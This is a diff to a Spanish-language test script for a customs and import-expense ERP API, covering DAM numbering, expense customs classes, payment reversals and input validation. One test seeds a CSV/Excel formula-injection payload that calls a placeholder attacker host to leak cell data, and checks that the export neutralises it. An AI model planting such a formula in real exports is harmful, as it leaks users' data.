@@ -62,7 +62,7 @@ _ejecutar("[ALEMBIC] alembic check (models.py == esquema)", ["-m", "alembic", "c
 # 3. CARGA DE LA APLICACIÓN Y TESTCLIENT
 # ==========================================
 import models, main
-from database import engine, SessionLocal, Base
+from database import SessionLocal
 from security import create_access_token, get_password_hash
 from dependencies import limiter
 from fastapi.testclient import TestClient
@@ -86,7 +86,7 @@ imp = models.CatImportador(nombre="IMP A", ruc="20000000001"); imp2 = models.Cat
 prov = models.CatProveedor(nombre="SUNAT", categoria="ESTADO_O_TRIBUTO")
 banco = models.CatBanco(nombre="BCP")
 doc = models.CatalogoDocumentoPago(nombre_documento="FACTURA", multiplicador_financiero=1)
-c_trib = models.CatConceptoPago(nombre="TRIBUTOS"); c_perc = models.CatConceptoPago(nombre="PERCEPCION"); c_otro = models.CatConceptoPago(nombre="FLETE LOCAL")
+c_trib = models.CatConceptoPago(nombre="TRIBUTOS", clase_aduanera="TRIBUTO"); c_perc = models.CatConceptoPago(nombre="PERCEPCION", clase_aduanera="PERCEPCION"); c_otro = models.CatConceptoPago(nombre="FLETE LOCAL")
 db.add_all([imp, imp2, prov, banco, doc, c_trib, c_perc, c_otro]); db.commit()
 
 def tok(n):
@@ -96,9 +96,24 @@ H = {n: tok(n) for n in users}
 
 def mk_maestro(fact, tipo="DEFINITIVO"):
     r = c.post("/maestros/", json={"numero_factura": fact, "id_importador": imp.id_importador, "tipo_valor": tipo}, headers=H["logi"]); return r.json()["id_maestro"]
+_NUMEROS_DAM = {}
+def num_dam(etiqueta):
+    """N° de DAM válido y estable para cada etiqueta de prueba ("DAM-V01" -> "118-2026-10-000001")."""
+    return _NUMEROS_DAM.setdefault(etiqueta, f"118-2026-10-{len(_NUMEROS_DAM) + 1:06d}")
 def mk_dam(idm, num, canal="VERDE"):
-    r = c.post("/dams/", json={"id_maestro": idm, "numero_de_dam": num, "canal_control": canal}, headers=H["logi"]); return r.json()["id_dam"]
+    r = c.post("/dams/", json={"id_maestro": idm, "numero_de_dam": num_dam(num), "canal_control": canal}, headers=H["logi"]); return r.json()["id_dam"]
+_SUFIJOS_CDA = {}
+def cda_para(idd, etiqueta):
+    """C.D.A. válido y estable para una etiqueta de prueba: la DAM del gasto (año de 2 dígitos) + un sufijo propio."""
+    db.expire_all(); numero = db.get(models.DetalleDam, idd).numero_de_dam   # 118-2026-10-000001
+    aduana, anio, regimen, correlativo = numero.split("-")
+    sufijo = _SUFIJOS_CDA.setdefault(etiqueta, len(_SUFIJOS_CDA) + 1)
+    return f"{aduana}-{anio[2:]}-{regimen}-{correlativo}-{sufijo}-1-01"
 def mk_gasto(idd, concepto, monto, moneda="USD", doc_n=None):
+    # Los gastos del Estado (tributos, percepción, OMC) llevan C.D.A.: la etiqueta de prueba se convierte en uno
+    clase = db.get(models.CatConceptoPago, concepto).clase_aduanera
+    if doc_n and clase not in (None, "NINGUNA"):
+        doc_n = cda_para(idd, doc_n)
     r = c.post("/gastos/", json={"id_dam": idd, "id_concepto": concepto, "id_proveedor": prov.id_proveedor, "id_tipo_doc": doc.id_tipo_doc,
                                   "monto_original": str(monto), "moneda": moneda, "numero_documento": doc_n}, headers=H["logi"])
     return r.json()["id_gasto"]
@@ -137,7 +152,7 @@ r = c.put(f"/dams/{d}", json={"estado_dam": "CON LEVANTE", "aforo_realizado": Tr
 chk("V01a", "Auditor no puede tocar DAMs", r.status_code == 403 and dam(d).estado_dam == "NUMERADA / EN EVALUACIÓN", f"{r.status_code} estado={dam(d).estado_dam}")
 r = c.put(f"/dams/{d}", json={"estado_dam": "CON LEVANTE"}, headers=H["logi"])
 chk("V01b", "Logística no puede saltar NUMERADA -> CON LEVANTE", r.status_code == 400, f"{r.status_code} {det(r)}")
-r = c.post("/dams/", json={"id_maestro": m, "numero_de_dam": "DAM-V01-B", "estado_dam": "CON LEVANTE", "aforo_realizado": True, "fecha_levante": "2026-01-01"}, headers=H["logi"])
+r = c.post("/dams/", json={"id_maestro": m, "numero_de_dam": num_dam("DAM-V01-B"), "estado_dam": "CON LEVANTE", "aforo_realizado": True, "fecha_levante": "2026-01-01"}, headers=H["logi"])
 chk("V01c", "Crear DAM ignora estado/aforo/fecha_levante enviados", r.status_code == 200 and r.json()["estado_dam"] == "NUMERADA / EN EVALUACIÓN" and not r.json()["aforo_realizado"], f"{r.status_code} {r.json().get('estado_dam')}")
 
 m = mk_maestro("F-V02"); d = mk_dam(m, "DAM-V02"); g = mk_gasto(d, c_trib.id_concepto, 5000)
@@ -200,11 +215,11 @@ r = c.put(f"/dams/{d}", json={"estado_dam": "CON LEVANTE"}, headers=H["logi"])
 chk("R2b", "Botón 'Aforo Conforme' -> CON LEVANTE + aforo_realizado", r.status_code == 200 and dam(d).estado_dam == "CON LEVANTE" and dam(d).aforo_realizado, f"{r.status_code} {dam(d).estado_dam} aforo={dam(d).aforo_realizado}")
 db.expire_all(); log = db.query(models.AuditLog).filter_by(accion="CAMBIO ESTADO DAM").order_by(models.AuditLog.id_log.desc()).first()
 chk("R2c", "Cambio de estado DAM queda en bitácora", log is not None and "PENDIENTE DE AFORO" in log.detalles, log.detalles if log else "sin log")
-r = c.put(f"/dams/{d}", json={"numero_de_dam": "DAM-R2", "serie": "S1", "canal_control": "ROJO", "estado_dam": "CON LEVANTE"}, headers=H["logi"])
+r = c.put(f"/dams/{d}", json={"numero_de_dam": num_dam("DAM-R2"), "serie": "S1", "canal_control": "ROJO", "estado_dam": "CON LEVANTE"}, headers=H["logi"])
 chk("R2d", "Guardar formulario completo de DAM (estado sin cambios) sigue funcionando", r.status_code == 200, str(r.status_code))
 
 m = mk_maestro("F-R3", "GARANTIZADO")
-rd = c.post("/dams/", json={"id_maestro": m, "numero_de_dam": "DAM-R3", "canal_control": "ROJO", "monto_valor_provisional_usd": "100"}, headers=H["logi"]); d = rd.json()["id_dam"]
+rd = c.post("/dams/", json={"id_maestro": m, "numero_de_dam": num_dam("DAM-R3"), "canal_control": "ROJO", "monto_valor_provisional_usd": "100"}, headers=H["logi"]); d = rd.json()["id_dam"]
 gt = mk_gasto(d, c_trib.id_concepto, 10, doc_n="T-R3"); gp = mk_gasto(d, c_perc.id_concepto, 10, doc_n="P-R3"); v = mk_voucher(100, num="OP-R3")
 pagar2(gt, v["id_voucher"], 10); pagar2(gp, v["id_voucher"], 10)
 s = [c.put(f"/dams/{d}", json={"estado_dam": e}, headers=H["logi"]).status_code for e in ["OBSERVADA / NOTIFICADA", "CON LEVANTE (GARANTÍA ACTIVA)", "EN REVISIÓN OMC (POST-LEVANTE)", "GARANTÍA CERRADA / LIQUIDADA"]]
@@ -228,6 +243,16 @@ m = mk_maestro("F-R7"); d = mk_dam(m, "DAM-R7"); g = mk_gasto(d, c_otro.id_conce
 r = pagar2(g, v["id_voucher"], "100.00")
 db.expire_all(); zd = db.query(models.RegistroPago).filter_by(id_gasto=g, es_ajuste_sistema=True).first()
 chk("R7", "Ajuste ZD por centavos sigue cerrando el gasto", r.status_code == 200 and gasto(g).estado_pago == "PAGADO" and zd is not None, f"{gasto(g).estado_pago} zd={'sí' if zd else 'no'}")
+
+# R7b: anular el pago principal revierte también el ajuste de centavos, devuelve el dinero y deja respaldo de ambos
+id_pago_r7 = r.json()["id_pago"]; id_zd_r7 = zd.id_pago if zd else None
+r_an = c.request("DELETE", f"/pagos/{id_pago_r7}", json={"motivo": "Prueba R7b: anulación con ajuste de centavos"}, headers=H["teso"])
+db.expire_all()
+quedan = db.query(models.RegistroPago).filter_by(id_gasto=g).count()
+respaldos = db.query(models.PagoEliminado).filter(models.PagoEliminado.id_gasto == g).count()
+chk("R7b", "Anular el pago revierte el ajuste ZD, devuelve el saldo al voucher, deja 2 respaldos y el gasto vuelve a PENDIENTE",
+    r_an.status_code == 200 and quedan == 0 and respaldos == 2 and voucher(v["id_voucher"]).saldo_disponible == Decimal("1000.00") and gasto(g).estado_pago == "PENDIENTE" and id_zd_r7 is not None,
+    f"{r_an.status_code} quedan={quedan} respaldos={respaldos} saldo={voucher(v['id_voucher']).saldo_disponible} estado={gasto(g).estado_pago}")
 
 m = mk_maestro("F-R8"); d = mk_dam(m, "DAM-R8"); g = mk_gasto(d, c_otro.id_concepto, 200); v = mk_voucher(500, num="OP-R8")
 p = pagar2(g, v["id_voucher"], 200).json()
@@ -322,7 +347,7 @@ m = mk_maestro("F-N9"); d = mk_dam(m, "DAM-N9")
 c.post("/gastos/", json={"id_dam": d, "id_concepto": c_otro.id_concepto, "id_proveedor": prov.id_proveedor, "id_tipo_doc": doc.id_tipo_doc, "monto_original": "1",
                          "observaciones": '=HYPERLINK("http://atacante.test/?d="&A1,"Ver")'}, headers=H["logi"])
 import openpyxl
-r = c.get("/gastos/exportar", params={"search": "DAM-N9"}, headers=H["audi"])
+r = c.get("/gastos/exportar", params={"search": num_dam("DAM-N9")}, headers=H["audi"])
 wb = openpyxl.load_workbook(io.BytesIO(r.content)); tipos = []; guiones_ok = True
 for ws in wb.worksheets:
     for row in ws.iter_rows():
@@ -334,7 +359,6 @@ for ws in wb.worksheets:
 chk("V17", "Texto con '=' se exporta como texto, no fórmula", tipos and all(t == "s" for t in tipos) and guiones_ok, f"tipos={tipos} marcadores '-' intactos={guiones_ok}")
 
 # V18: tiempo de login
-from dependencies import limiter
 limiter.enabled = False
 def t(u):
     s = time.perf_counter(); c.post("/login", data={"username": u, "password": "mala"}); return time.perf_counter() - s
@@ -458,7 +482,7 @@ chk("S6", "Sin cookie ni Bearer -> 401", r.status_code == 401, f"{r.status_code}
 r = anon.post("/login", data={"username": "teso", "password": "Clave123!"}, headers={"X-Auth-Mode": "bearer"})
 tok = r.json().get("access_token")
 r2 = anon.get("/me", headers={"Authorization": f"Bearer {tok}"})
-chk("S7", "Modo script (X-Auth-Mode: bearer) entrega token y funciona como Bearer (inversor_masivo.py)", bool(tok) and r2.status_code == 200, f"token={'sí' if tok else 'no'} /me={r2.status_code}")
+chk("S7", "Modo script (X-Auth-Mode: bearer) entrega token y funciona como Bearer (scripts/cargar_plantillas.py)", bool(tok) and r2.status_code == 200, f"token={'sí' if tok else 'no'} /me={r2.status_code}")
 
 forjada = _TC(main.app); forjada.cookies.set("erp_session", "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJhZG1pbiJ9.firma-falsa")
 r = forjada.get("/me")
@@ -473,7 +497,7 @@ _lim.enabled = True
 print("\n=========== G) REVERSIÓN AUTOMÁTICA DE LEVANTE (caso GF-26522 / GF-26222) ===========")
 _c_omc = db.query(models.CatConceptoPago).filter_by(nombre="OMC").first()
 if not _c_omc:
-    _c_omc = models.CatConceptoPago(nombre="OMC"); db.add(_c_omc); db.commit()
+    _c_omc = models.CatConceptoPago(nombre="OMC", clase_aduanera="OMC"); db.add(_c_omc); db.commit()
 
 def maestro_estado(idm):
     db.expire_all(); mm = db.get(models.MaestroImportacion, idm); return mm.estado_documentario, mm.fecha_levante_maestro
@@ -538,6 +562,251 @@ chk("G9", "Dos gastos de tributos: con uno solo pagado NO hay levante; con ambos
 
 
 # ==========================================
+# H) CLASE ADUANERA DEL CONCEPTO (el levante ya no depende del NOMBRE)
+# ==========================================
+print("\n=========== H) CLASE ADUANERA DEL CONCEPTO ===========")
+
+def concepto(idc):
+    db.expire_all(); return db.get(models.CatConceptoPago, idc)
+
+def mk_concepto(nombre, clase=None, who="admin"):
+    body = {"nombre": nombre}
+    if clase is not None:
+        body["clase_aduanera"] = clase
+    return c.post("/conceptos/", json=body, headers=H[who])
+
+# H1: al crear sin indicar la clase, el servidor la propone según el nombre (igual que antes de la migración)
+r1 = mk_concepto("TRIBUTOS ADUANEROS H1"); r2 = mk_concepto("Percepción IGV H1"); r3 = mk_concepto("AJUSTE OMC H1"); r4 = mk_concepto("ALMACENAJE H1")
+clases_h1 = [x.json().get("clase_aduanera") for x in (r1, r2, r3, r4)]
+chk("H1", "Concepto creado sin clase: se propone según el nombre", clases_h1 == ["TRIBUTO", "PERCEPCION", "OMC", "NINGUNA"], f"{clases_h1}")
+
+# H2: la clase enviada manda sobre el nombre, y un valor inválido se rechaza
+r_ok = mk_concepto("DERECHOS SUNAT H2", "TRIBUTO"); r_no = mk_concepto("TRIBUTOS MUNICIPALES H2", "NINGUNA"); r_mal = mk_concepto("CONCEPTO H2", "TRIBUTOS")
+chk("H2", "La clase explícita manda sobre el nombre; un valor fuera de catálogo se rechaza (422)",
+    r_ok.json().get("clase_aduanera") == "TRIBUTO" and r_no.json().get("clase_aduanera") == "NINGUNA" and r_mal.status_code == 422,
+    f"{r_ok.json().get('clase_aduanera')} / {r_no.json().get('clase_aduanera')} / {r_mal.status_code}")
+id_trib_h = r_ok.json()["id_concepto"]; id_falso_h = r_no.json()["id_concepto"]
+id_perc_h = mk_concepto("ADELANTO IGV H2", "PERCEPCION").json()["id_concepto"]
+
+# H3: conceptos cuyo NOMBRE no dice "tributo" ni "percepción" pero cuya CLASE sí -> dan levante al pagarse
+mh = mk_maestro("F-H3"); dh = mk_dam(mh, "DAM-H3", "VERDE")
+gth = mk_gasto(dh, id_trib_h, 40, doc_n="T-H3"); gph = mk_gasto(dh, id_perc_h, 4, doc_n="P-H3")
+e_reg = dam(dh).estado_dam
+vh = mk_voucher(44, num="OP-H3")
+pagar2(gth, vh["id_voucher"], 40); pagar2(gph, vh["id_voucher"], 4)
+chk("H3", "La proforma se reconoce por la CLASE del concepto, no por su nombre", e_reg == "PENDIENTE PAGO PROFORMA" and dam(dh).estado_dam == "CON LEVANTE", f"registro={e_reg} pago={dam(dh).estado_dam}")
+
+# H4: un concepto llamado "TRIBUTOS..." pero de clase NINGUNA no activa la proforma
+mh4 = mk_maestro("F-H4"); dh4 = mk_dam(mh4, "DAM-H4", "VERDE")
+mk_gasto(dh4, id_falso_h, 10, doc_n="X-H4"); mk_gasto(dh4, id_perc_h, 1, doc_n="P-H4")
+chk("H4", "Un nombre con la palabra TRIBUTOS y clase NINGUNA no activa la proforma", dam(dh4).estado_dam == "NUMERADA / EN EVALUACIÓN", f"{dam(dh4).estado_dam}")
+
+# H5: renombrar un concepto NO cambia su clase ni el levante de las DAMs que lo usan
+mh5 = mk_maestro("F-H5"); dh5 = mk_dam(mh5, "DAM-H5", "VERDE")
+gt5 = mk_gasto(dh5, id_trib_h, 30, doc_n="T-H5"); gp5 = mk_gasto(dh5, id_perc_h, 3, doc_n="P-H5")
+r_ren = c.put(f"/conceptos/{id_trib_h}", json={"nombre": "ARANCELES H5"}, headers=H["admin"])
+r_nul = c.put(f"/conceptos/{id_trib_h}", json={"clase_aduanera": None}, headers=H["admin"])
+v5 = mk_voucher(33, num="OP-H5"); pagar2(gt5, v5["id_voucher"], 30); pagar2(gp5, v5["id_voucher"], 3)
+chk("H5", "Renombrar el concepto (o enviar la clase vacía) conserva la clase y el levante sigue funcionando",
+    r_ren.status_code == 200 and r_nul.status_code == 200 and concepto(id_trib_h).nombre == "ARANCELES H5" and concepto(id_trib_h).clase_aduanera == "TRIBUTO" and dam(dh5).estado_dam == "CON LEVANTE",
+    f"{r_ren.status_code}/{r_nul.status_code} clase={concepto(id_trib_h).clase_aduanera} dam={dam(dh5).estado_dam}")
+
+# H6: cambiar la clase desde el catálogo; roles sin permiso no pueden
+r_cam = c.put(f"/conceptos/{id_falso_h}", json={"clase_aduanera": "OMC"}, headers=H["logi"])
+r_aud = c.put(f"/conceptos/{id_falso_h}", json={"clase_aduanera": "TRIBUTO"}, headers=H["audi"])
+chk("H6", "Logística puede cambiar la clase; Auditoría no (403)", r_cam.status_code == 200 and concepto(id_falso_h).clase_aduanera == "OMC" and r_aud.status_code == 403, f"{r_cam.status_code} clase={concepto(id_falso_h).clase_aduanera} audi={r_aud.status_code}")
+
+# H7: carga masiva por Excel, con y sin la columna clase_aduanera
+def subir_conceptos(filas, columnas):
+    libro = openpyxl.Workbook(); hoja = libro.active; hoja.append(columnas)
+    for f in filas:
+        hoja.append(f)
+    buf = io.BytesIO(); libro.save(buf); buf.seek(0)
+    return c.post("/admin/carga-masiva?catalogo=conceptos", files={"archivo": ("conceptos.xlsx", buf.getvalue(), "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet")}, headers=H["admin"])
+
+r_sin = subir_conceptos([["TRIBUTOS H7", None, "FIJO_DESPACHO"], ["PERCEPCION OMC H7", None, "FIJO_DESPACHO"], ["MULTAS H7", None, "EXTRAORDINARIO"]], ["nombre_concepto", "descripcion", "tipo_gasto"])
+r_con = subir_conceptos([["LIQUIDACION H7", None, "FIJO_DESPACHO", "omc"], ["ERRADO H7", None, "FIJO_DESPACHO", "TRIBUTOS"]], ["nombre_concepto", "descripcion", "tipo_gasto", "clase_aduanera"])
+def clase_de(nombre):
+    db.expire_all(); x = db.query(models.CatConceptoPago).filter_by(nombre=nombre).first(); return x.clase_aduanera if x else None
+clases_h7 = [clase_de(n) for n in ("TRIBUTOS H7", "PERCEPCION OMC H7", "MULTAS H7", "LIQUIDACION H7", "ERRADO H7")]
+chk("H7", "Excel sin la columna: clase según el nombre; con la columna: se respeta y un valor inválido se reporta sin insertar",
+    r_sin.status_code == 200 and r_sin.json()["insertados"] == 3 and r_con.json()["insertados"] == 1 and r_con.json()["errores_count"] == 1
+    and clases_h7 == ["TRIBUTO", "OMC", "NINGUNA", "OMC", None],
+    f"sin={r_sin.json().get('insertados')} con={r_con.json().get('insertados')}/{r_con.json().get('errores_count')} clases={clases_h7}")
+
+# H8: una fila con error en el Excel no debe borrar las filas buenas anteriores
+r_dup = subir_conceptos([["BUENO UNO H8", None, "FIJO_DESPACHO"], ["TRIBUTOS H7", None, "FIJO_DESPACHO"], ["BUENO DOS H8", None, "FIJO_DESPACHO"]], ["nombre_concepto", "descripcion", "tipo_gasto"])
+existen_h8 = [clase_de(n) is not None for n in ("BUENO UNO H8", "BUENO DOS H8")]
+chk("H8", "Carga masiva: una fila duplicada se reporta y las demás filas SÍ quedan guardadas",
+    r_dup.json().get("insertados") == 2 and r_dup.json().get("errores_count") == 1 and existen_h8 == [True, True],
+    f"insertados={r_dup.json().get('insertados')} errores={r_dup.json().get('errores_count')} guardados={existen_h8}")
+
+
+# ==========================================
+# I) CATÁLOGOS ESTÁNDAR (rutas generadas por routers/catalogo_generico.py)
+# ==========================================
+print("\n=========== I) CATÁLOGOS ESTÁNDAR ===========")
+r_b1 = c.post("/bancos/", json={"nombre": "BANCO I1"}, headers=H["teso"])
+r_b2 = c.post("/bancos/", json={"nombre": "BANCO I1"}, headers=H["teso"])
+r_b3 = c.post("/bancos/", json={"nombre": "BANCO I1B"}, headers=H["logi"])
+chk("I1", "Bancos: Tesorería crea; nombre duplicado responde 400 con mensaje (antes 500); Logística 403",
+    r_b1.status_code == 200 and r_b2.status_code == 400 and "ya está registrado" in det(r_b2) and r_b3.status_code == 403,
+    f"{r_b1.status_code}/{r_b2.status_code} {det(r_b2)} / {r_b3.status_code}")
+
+id_b = r_b1.json()["id_banco"]
+r_baja = c.delete(f"/bancos/{id_b}", headers=H["teso"])
+activos = [b["id_banco"] for b in c.get("/bancos/", headers=H["audi"]).json()]
+todos = [b["id_banco"] for b in c.get("/bancos/?mostrar_inactivos=true", headers=H["audi"]).json()]
+r_rest = c.put(f"/bancos/{id_b}/restaurar", headers=H["teso"])
+chk("I2", "Baja lógica: mensaje, desaparece del listado de activos, aparece con mostrar_inactivos y se restaura",
+    r_baja.json().get("mensaje") == "El banco 'BANCO I1' ha sido desactivado correctamente." and id_b not in activos and id_b in todos
+    and r_rest.status_code == 200 and r_rest.json()["estado_registro"] == "ACTIVO",
+    f"{r_baja.json()} activo={id_b in activos} todos={id_b in todos} restaurado={r_rest.json().get('estado_registro')}")
+
+r_a1 = c.post("/almacenes/", json={"nombre": "ALMACEN I3"}, headers=H["logi"]); r_a2 = c.post("/almacenes/", json={"nombre": "ALMACEN I3B"}, headers=H["logi"])
+r_a3 = c.put(f"/almacenes/{r_a2.json()['id_almacen']}", json={"nombre": "ALMACEN I3"}, headers=H["logi"])
+r_a4 = c.put("/almacenes/999999", json={"nombre": "X"}, headers=H["logi"])
+chk("I3", "Modificar con nombre ya usado responde 400 (antes 500); id inexistente 404 con mensaje propio",
+    r_a3.status_code == 400 and r_a4.status_code == 404 and det(r_a4) == "Almacén no encontrado", f"{r_a3.status_code} {det(r_a3)} / {r_a4.status_code} {det(r_a4)}")
+
+r_p = c.post("/proveedores/", json={"nombre": "PROVEEDOR I4", "ruc": "   "}, headers=H["logi"])
+r_p2 = c.post("/proveedores/", json={"nombre": "PROVEEDOR I4B", "ruc": " 20100047218 "}, headers=H["logi"])
+chk("I4", "Proveedores: RUC vacío se guarda como nulo y con espacios se recorta",
+    r_p.json().get("ruc") is None and r_p2.json().get("ruc") == "20100047218", f"{r_p.json().get('ruc')!r} / {r_p2.json().get('ruc')!r}")
+
+r_f1 = c.delete(f"/bancos/{banco.id_banco}/fisico", headers=H["admin"])
+r_f2 = c.delete(f"/bancos/{id_b}/fisico", headers=H["teso"])
+r_f3 = c.delete(f"/bancos/{id_b}/fisico", headers=H["admin"])
+chk("I5", "Borrado físico: si el registro está en uso responde 400; solo SuperAdmin; un registro libre se elimina",
+    r_f1.status_code == 400 and r_f2.status_code == 403 and r_f3.status_code == 200, f"{r_f1.status_code} {det(r_f1)} / {r_f2.status_code} / {r_f3.status_code}")
+
+
+# ==========================================
+# J) REGLA ÚNICA DE AMORTIZACIÓN (registrar, anular y reportes deben coincidir)
+# ==========================================
+print("\n=========== J) REGLA ÚNICA DE AMORTIZACIÓN ===========")
+c.put("/tipo-cambio/", json={"fecha": str(datetime.date.today()), "precio_compra": "2.9900", "precio_venta": "3.0000"}, headers=H["teso"])
+mj = mk_maestro("F-J1"); dj = mk_dam(mj, "DAM-J1"); gj = mk_gasto(dj, c_otro.id_concepto, "1.05", "USD", doc_n="J-1")
+vj = mk_voucher(100, "PEN", num="OP-J1")
+# Tres pagos de S/ 1.00 a TC 3.00 amortizan USD 0.33 cada uno (0.99): saldo USD 0.06 -> PARCIAL.
+# Un cuarto pago igual supera el saldo y se rechaza por sobrepago.
+r_j = [pagar2(gj, vj["id_voucher"], "1.00", "PEN", "3.00").status_code for _ in range(4)]
+db.expire_all()
+pagos_j = db.query(models.RegistroPago).filter_by(id_gasto=gj, estado_registro="ACTIVO").order_by(models.RegistroPago.id_pago).all()
+# Un pago de S/ 0.03 (USD 0.01) deja 0.05: cierre automático con ajuste de centavos. Luego se anula ese pago:
+# el ajuste se revierte y, con la regla única, el gasto vuelve a PARCIAL (antes la anulación lo daba por PAGADO).
+r_extra = pagar2(gj, vj["id_voucher"], "0.03", "PEN", "3.00")
+id_extra = r_extra.json().get("id_pago")
+r_anul = c.request("DELETE", f"/pagos/{id_extra}", json={"motivo": "Prueba J1: anular pago chico"}, headers=H["teso"])
+liq = c.get(f"/maestros/{mj}/liquidacion-gastos", headers=H["teso"])
+saldo_liq = None
+if liq.status_code == 200:
+    for gg in liq.json().get("gastos", []):
+        if gg.get("numero_documento") == "J-1":
+            saldo_liq = gg.get("saldo_pendiente")
+chk("J1", "Tras anular un pago, el gasto conserva el estado de la regla de registro (PARCIAL con saldo USD 0.06) y la liquidación muestra el mismo saldo",
+    r_j == [200, 200, 200, 400] and len(pagos_j) == 3 and r_anul.status_code == 200 and gasto(gj).estado_pago == "PARCIAL" and saldo_liq in (0.06, "0.06"),
+    f"pagos={len(pagos_j)} anulación={r_anul.status_code} estado={gasto(gj).estado_pago} saldo_liquidación={saldo_liq} (liq {liq.status_code})")
+
+
+# ==========================================
+# K) VALIDACIÓN DE LO QUE SE DIGITA (fase 5)
+# ==========================================
+print("\n=========== K) VALIDACIÓN DE LO QUE SE DIGITA ===========")
+from domain.validaciones import digito_verificador_ruc
+
+
+def ruc_valido(base10):
+    return base10 + str(digito_verificador_ruc(base10))
+
+
+def mensajes(r):
+    detalle = r.json().get("detail")
+    return " | ".join(d["msg"] for d in detalle) if isinstance(detalle, list) else str(detalle)
+
+
+# K1: RUC con dígito verificador incorrecto se rechaza con un mensaje en español
+r_k1 = c.post("/importadores/", json={"nombre": "IMP K1", "ruc": "20100047219"}, headers=H["logi"])
+r_k1b = c.post("/importadores/", json={"nombre": "IMP K1B", "ruc": " 2010-0047-218 "}, headers=H["logi"])
+chk("K1", "RUC: dígito verificador incorrecto -> 422 en español; con espacios/guiones se guarda limpio",
+    r_k1.status_code == 422 and "dígito verificador" in mensajes(r_k1) and r_k1b.json().get("ruc") == "20100047218",
+    f"{r_k1.status_code} {mensajes(r_k1)[:80]} / {r_k1b.json().get('ruc')}")
+
+# K2: un importador antiguo con RUC fuera de formato se puede renombrar; cambiarle el RUC por uno inválido no
+imp_viejo = models.CatImportador(nombre="IMPORTADOR ANTIGUO K2", ruc="123"); db.add(imp_viejo); db.commit()
+r_k2a = c.put(f"/importadores/{imp_viejo.id_importador}", json={"nombre": "IMPORTADOR ANTIGUO K2 SAC", "ruc": "123"}, headers=H["logi"])
+r_k2b = c.put(f"/importadores/{imp_viejo.id_importador}", json={"ruc": "20999999999"}, headers=H["logi"])
+r_k2c = c.put(f"/importadores/{imp_viejo.id_importador}", json={"ruc": ruc_valido("2060000001")}, headers=H["logi"])
+chk("K2", "RUC antiguo: editar otro dato no lo exige válido; cambiarlo sí (inválido 422, válido 200)",
+    r_k2a.status_code == 200 and r_k2b.status_code == 422 and r_k2c.status_code == 200,
+    f"{r_k2a.status_code} / {r_k2b.status_code} {mensajes(r_k2b)[:60]} / {r_k2c.status_code}")
+
+# K3: proveedor del exterior admite su identificación tributaria; uno nacional exige RUC válido
+r_k3a = c.post("/proveedores/", json={"nombre": "SHIPPER K3", "ruc": "US-99", "categoria": "INTERNACIONAL"}, headers=H["logi"])
+r_k3b = c.post("/proveedores/", json={"nombre": "NACIONAL K3", "ruc": "US-99", "categoria": "NACIONAL"}, headers=H["logi"])
+chk("K3", "Proveedor del exterior guarda su identificación libre; nacional con RUC inválido -> 422",
+    r_k3a.status_code == 200 and r_k3a.json().get("ruc") == "US-99" and r_k3b.status_code == 422,
+    f"{r_k3a.status_code} {r_k3a.json().get('ruc')} / {r_k3b.status_code}")
+
+# K4: N° de DAM normalizado, repetido con mensaje claro, inválido en español
+mk4 = mk_maestro("F-K4")
+r_k4a = c.post("/dams/", json={"id_maestro": mk4, "numero_de_dam": "118-26-10-77", "canal_control": "VERDE"}, headers=H["logi"])
+r_k4b = c.post("/dams/", json={"id_maestro": mk4, "numero_de_dam": "118 2026 10 000077", "canal_control": "VERDE"}, headers=H["logi"])
+r_k4c = c.post("/dams/", json={"id_maestro": mk4, "numero_de_dam": "DAM-77", "canal_control": "VERDE"}, headers=H["logi"])
+chk("K4", "DAM: '118-26-10-77' se guarda como 118-2026-10-000077; repetida -> 400 con su contenedor; formato inválido -> 422",
+    r_k4a.json().get("numero_de_dam") == "118-2026-10-000077" and r_k4b.status_code == 400 and "F-K4" in det(r_k4b)
+    and r_k4c.status_code == 422 and "Formato esperado" in mensajes(r_k4c),
+    f"{r_k4a.json().get('numero_de_dam')} / {r_k4b.status_code} {det(r_k4b)[:60]} / {r_k4c.status_code}")
+
+# K5: una DAM antigua con otro formato se edita sin tocar su número; cambiarlo exige el formato
+dam_vieja = models.DetalleDam(id_maestro=mk4, numero_de_dam="DAM ANTIGUA K5", canal_control="VERDE"); db.add(dam_vieja); db.commit()
+r_k5a = c.put(f"/dams/{dam_vieja.id_dam}", json={"numero_de_dam": "DAM ANTIGUA K5", "serie": "S9"}, headers=H["logi"])
+r_k5b = c.put(f"/dams/{dam_vieja.id_dam}", json={"numero_de_dam": "118-2026-10-000077"}, headers=H["logi"])
+r_k5c = c.put(f"/dams/{dam_vieja.id_dam}", json={"numero_de_dam": "118-2026-10-78"}, headers=H["logi"])
+chk("K5", "DAM antigua: editar la serie no exige formato; cambiar el número a uno repetido 400, a uno válido se normaliza",
+    r_k5a.status_code == 200 and r_k5b.status_code == 400 and r_k5c.json().get("numero_de_dam") == "118-2026-10-000078",
+    f"{r_k5a.status_code} / {r_k5b.status_code} / {r_k5c.json().get('numero_de_dam')}")
+
+# K6: comprobante de proveedor nacional normalizado y validado al crear y al editar; del exterior queda libre
+prov_nac = c.post("/proveedores/", json={"nombre": "NACIONAL K6", "ruc": ruc_valido("2060000002")}, headers=H["logi"]).json()
+prov_ext = r_k3a.json()
+dk6 = mk_dam(mk4, "DAM-K6")
+def gasto_k6(proveedor, numero):
+    return c.post("/gastos/", json={"id_dam": dk6, "id_concepto": c_otro.id_concepto, "id_proveedor": proveedor["id_proveedor"],
+                                     "id_tipo_doc": doc.id_tipo_doc, "monto_original": "10", "numero_documento": numero}, headers=H["logi"])
+r_k6a = gasto_k6(prov_nac, " f001 - 5 ")
+r_k6b = gasto_k6(prov_nac, "F001123")
+r_k6c = gasto_k6(prov_nac, "F001-6")
+r_k6d = gasto_k6(prov_ext, "INV-2026/55")
+r_k6e = c.put(f"/gastos/{r_k6c.json().get('id_gasto')}", json={"numero_documento": "F001-5"}, headers=H["logi"])
+r_k6f = c.put(f"/gastos/{r_k6c.json().get('id_gasto')}", json={"numero_documento": "f001-7"}, headers=H["logi"])
+chk("K6", "Comprobante nacional: 'f001 - 5' -> F001-00000005, sin guion 422, editar a uno repetido 400 (antes se aceptaba) y se normaliza al editar; del exterior se guarda tal cual",
+    r_k6a.json().get("numero_documento") == "F001-00000005" and r_k6b.status_code == 422
+    and r_k6d.json().get("numero_documento") == "INV-2026/55" and r_k6e.status_code == 400
+    and r_k6f.json().get("numero_documento") == "F001-00000007",
+    f"{r_k6a.json().get('numero_documento')} / {r_k6b.status_code} / {r_k6d.json().get('numero_documento')} / {r_k6e.status_code} / {r_k6f.json().get('numero_documento')}")
+
+# K7: los errores de formato llegan en español y con el nombre del campo en pantalla
